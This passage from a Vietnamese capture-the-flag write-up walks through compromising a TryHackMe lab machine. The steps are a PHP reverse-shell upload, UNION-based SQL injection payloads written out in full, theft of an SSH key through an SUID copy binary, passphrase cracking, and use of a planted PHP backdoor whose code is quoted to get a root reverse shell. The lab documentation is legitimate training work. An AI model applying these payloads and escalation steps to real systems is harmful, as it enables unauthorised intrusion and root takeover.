+![/images/writeups/thm-web-medium/image101.png](/images/writeups/thm-web-medium/image101.png)
+
+![/images/writeups/thm-web-medium/image102.png](/images/writeups/thm-web-medium/image102.png)
+
+Thay địa chỉ ip và cổng của ta để nhận shell.
+
+Tiếp theo, ta bật listener và up file PHP reverse shell lên trang web.
+
+![/images/writeups/thm-web-medium/image103.png](/images/writeups/thm-web-medium/image103.png)
+
+![/images/writeups/thm-web-medium/image104.png](/images/writeups/thm-web-medium/image104.png)
+
+Thử truy cập để thực thi shell, nhưng tên file đã bị đổi một cách ngẫu nhiên, đúng như thông điệp ở trên.
+
+![/images/writeups/thm-web-medium/image105.png](/images/writeups/thm-web-medium/image105.png)
+
+Tiếp theo, ta sẽ tận dụng SQLI ban nãy để tìm ra tên của file sau khi đổi.
+
+Đầu tiên, xem bảng chats: 1337' union select 1,2,group_concat(column_name),4,5,6,7,8,9,10 from information_schema.columns where table_name='chats'-- -
+
+![/images/writeups/thm-web-medium/image106.png](/images/writeups/thm-web-medium/image106.png)
+
+Có 4 cột: dt, file, msg, uname. Tiếp theo, dump nội dung cột file và uname để biết tên file và người đã uploads: 1337' union select 1,2,group_concat(uname,0x3a,file separator 0x0a),4,5,6,7,8,9,10 from chats-- -
+
+![/images/writeups/thm-web-medium/image107.png](/images/writeups/thm-web-medium/image107.png)
+
+Đã thấy tên file shell mà ta up ban nãy, truy cập vào http://chat.olympus.thm/uploads/231dbf9e230265fc51be0df663780f13.php để thực thi.
+
+![/images/writeups/thm-web-medium/image108.png](/images/writeups/thm-web-medium/image108.png)
+
+Kiểm tra listener.
+
+![/images/writeups/thm-web-medium/image109.png](/images/writeups/thm-web-medium/image109.png)
+
+Khai thác thành công, ta đã lấy được shell. Thông tin cho thấy ta đang chạy dưới quyền www-data.
+
+Tiếp theo, ta sẽ ổn định shell bằng câu lệnh: python3 -c 'import pty; pty.spawn("/bin/bash")'
+
+![/images/writeups/thm-web-medium/image110.png](/images/writeups/thm-web-medium/image110.png)
+
+Thực hiện tìm kiếm trong thư mục home của www-data, ta đã thấy flag thứ 2 cùng với 1 thông điệp.
+
+![/images/writeups/thm-web-medium/image111.png](/images/writeups/thm-web-medium/image111.png)
+
+Tiếp theo, ta sẽ tìm cách leo thang đặc quyền bằng vector khá điển hình: SUID.
+
+![/images/writeups/thm-web-medium/image112.png](/images/writeups/thm-web-medium/image112.png)
+
+Phát hiện một binary đáng chú ý:
+
+-rwsr-xr-x 1 zeus zeus 17728 Apr 18  2022 /usr/bin/cputils. owner là zeus (không phải root), và tên cputils không phải là binary chuẩn của Linux.
+
+Ta thử chạy file này.
+
+![/images/writeups/thm-web-medium/image113.png](/images/writeups/thm-web-medium/image113.png)
+
+Có vẻ như đây là một chương trình coppy file dưới quyền của zeus.
+
+Ở phía trên , ta thấy binary drwx------ 2 zeus zeus 4096 Apr 14 2022 .ssh có quyền 700 ( chỉ chủ sở hữu nắm toàn quyền, còn lại k ai có quyền gì cả )
+
+![/images/writeups/thm-web-medium/image114.png](/images/writeups/thm-web-medium/image114.png)
+
+Vậy ta sẽ lợi dụng chương trình coppy file này để lấy SSH private key của file id_rsa, mục tiêu là SSH trực tiếp vào máy với quyền zeus.
+
+![/images/writeups/thm-web-medium/image115.png](/images/writeups/thm-web-medium/image115.png)
+
+Đã lấy được SSH key thành công.
+
+![/images/writeups/thm-web-medium/image116.png](/images/writeups/thm-web-medium/image116.png)
+
+Tuy nhiên key này đã có passphrase bảo vệ, nó được mã hoá đối xứng bằng AES.
+
+![/images/writeups/thm-web-medium/image117.png](/images/writeups/thm-web-medium/image117.png)
+
+Ta sẽ cần phải crack passphrase bằng john.
+
+![/images/writeups/thm-web-medium/image118.png](/images/writeups/thm-web-medium/image118.png)
+
+Đã tìm thấy passphrase của key là snowflake. Thực hiện SSH vào zeus.
+
+![/images/writeups/thm-web-medium/image119.png](/images/writeups/thm-web-medium/image119.png)
+
+Sau khi kiểm tra id và group của zeus, ta phát hiện zeos thuộc nhóm sudo.
+
+![/images/writeups/thm-web-medium/image120.png](/images/writeups/thm-web-medium/image120.png)
+
+Tuy nhiên, nó cần mật khẩu của zeus, thứ mà ta ko có.
+
+![/images/writeups/thm-web-medium/image121.png](/images/writeups/thm-web-medium/image121.png)
+
+Kiểm tra nhóm khả nghi zeus : find / -group zeus 2>/dev/null, ta thấy zeus có quyền truy cập vào thư mục của root /var/www/html/.
+
+![/images/writeups/thm-web-medium/image122.png](/images/writeups/thm-web-medium/image122.png)
+
+Thực hiện trích xuất thư mục.
+
+![/images/writeups/thm-web-medium/image123.png](/images/writeups/thm-web-medium/image123.png)
+
+Phát hiện thư mục khả khi: /var/www/html/0aB44fdS3eDnLkpsz3deGv8TttR4sc/
+
+![/images/writeups/thm-web-medium/image124.png](/images/writeups/thm-web-medium/image124.png)
+
+Phát hiện một file backdoor php.
+
+![/images/writeups/thm-web-medium/image125.png](/images/writeups/thm-web-medium/image125.png)
+
+Phân tích backdoor VIGQFQFMYOST.php
+
+3 điểm cốt lõi:
+
+1. Xác thực bằng password hard-code:
+
+php
+
+```
+$pass = "a7c5ffcf139742f52a5267c4a067H129";
+```
+
+Truy cập file → nhập đúng pass này mới vào được.
+
+2. Nhận IP và port qua URL:
+
+php
+
+```
+$ip = $_GET["ip"];
+$port = $_GET["port"];
+```
+
+Sau khi xác thực, gọi URL dạng ?ip=`<attacker_IP>`&port=`<port>` để kích hoạt shell gọi ngược về máy bạn.
+
+3. Chạy shell qua SUID binary ẩn:
+
+php
+
+```
+$suid_bd = "/lib/defended/libc.so.99";
+$shell = "uname -a; w; $suid_bd";
+```
+
+/lib/defended/libc.so.99 là binary có SUID bit chạy với quyền root được cài sẵn — đây là lý do shell bạn nhận được sẽ có quyền root, không phải quyền www-data hay zeus.
+
+Ta sẽ tiến hành khai thác Reverse Shell để lên root.
+
+Serve file backdoor qua PHP server.
+
+![/images/writeups/thm-web-medium/image126.png](/images/writeups/thm-web-medium/image126.png)
+
+Mở listener trên máy tấn công
+
+![/images/writeups/thm-web-medium/image127.png](/images/writeups/thm-web-medium/image127.png)
+
+Truy cập backdoor từ trình duyệt.
+
+![/images/writeups/thm-web-medium/image128.png](/images/writeups/thm-web-medium/image128.png)
+
+Để cho thuận tiện thì ta sẽ dùng curl để gửi request thay vì thao tác trên trình duyệt.
+
+Tiến hành gửi request kèm thông tin ip, cổng và mật khẩu tới backdoor.
+
+Ngay lập tức ta đã nhận đc shell với quyền root trên listener.
+
+![/images/writeups/thm-web-medium/image129.png](/images/writeups/thm-web-medium/image129.png)
+
+Tiếp theo, tìm grep tìm patten `flag{` trên toàn hệ thống, ta nhận được cờ thứ 3.
+
+![/images/writeups/thm-web-medium/image130.png](/images/writeups/thm-web-medium/image130.png)
+
+Từ thông điệp nhận được trong file này, ta tìm cờ thứ 4 theo regex trên /etc, dưới quyền root.
+
+![/images/writeups/thm-web-medium/image131.png](/images/writeups/thm-web-medium/image131.png)
+
+Đã tìm ra cờ cuối cùng.
+
+![/images/writeups/thm-web-medium/image132.png](/images/writeups/thm-web-medium/image132.png)
